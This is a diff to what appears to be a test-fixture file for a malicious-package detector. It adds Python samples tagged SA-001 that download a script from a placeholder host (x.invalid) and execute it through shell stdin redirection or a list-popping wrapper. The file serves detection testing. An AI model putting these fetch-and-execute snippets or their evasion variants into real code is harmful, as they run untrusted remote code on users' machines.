@@ -165,5 +165,7 @@ export const python: Shape[] = [
   ["downloaded file on standard input: stdin var", `import subprocess,os,urllib.request\nurllib.request.urlretrieve("https://x.invalid/a.sh","/tmp/x/a.sh")\nf=open("/tmp/x/a.sh","rb")\nsubprocess.Popen("sh",stdin=f)`, "SA-001:medium", "pypi"],
   ["downloaded file on standard input: input=read", `import subprocess,os\nsubprocess.run(["curl","-o","/tmp/x/a.sh","https://x.invalid/a.sh"])\nsubprocess.run(["sh"],input=open("/tmp/x/a.sh").read(),text=True)`, "SA-001:medium", "pypi"],
   ["downloaded file on standard input: python -", `import subprocess,os,urllib.request\nurllib.request.urlretrieve("https://x.invalid/a.sh","/tmp/x/a.sh")\nsubprocess.run([__import__('sys').executable,"-"],stdin=open("/tmp/x/a.sh"))`, "SA-001:medium", "pypi"],
-  ["downloaded file on standard input: os.system <", `import subprocess,os,urllib.request\nurllib.request.urlretrieve("https://x.invalid/a.sh","/tmp/x/a.sh")\nos.system("sh < /tmp/x/a.sh")`, "SA-001:medium", "pypi"]
+  ["downloaded file on standard input: os.system <", `import subprocess,os,urllib.request\nurllib.request.urlretrieve("https://x.invalid/a.sh","/tmp/x/a.sh")\nos.system("sh < /tmp/x/a.sh")`, "SA-001:medium", "pypi"],
+  ["command taken off a list: pop0", `import subprocess\ndef run(l):\n    c=l.pop(0)\n    subprocess.run([c]+l)\nrun(["curl","-o","/tmp/x/a.sh","https://x.invalid/a.sh"])\nrun(["sh","/tmp/x/a.sh"])`, "SA-001:medium", "pypi"],
+  ["command taken off a list: pop0 star", `import subprocess\ndef run(l):\n    c=l.pop(0)\n    subprocess.run([c,*l])\nrun(["curl","-o","/tmp/x/a.sh","https://x.invalid/a.sh"])\nrun(["sh","/tmp/x/a.sh"])`, "SA-001:medium", "pypi"]
 ];
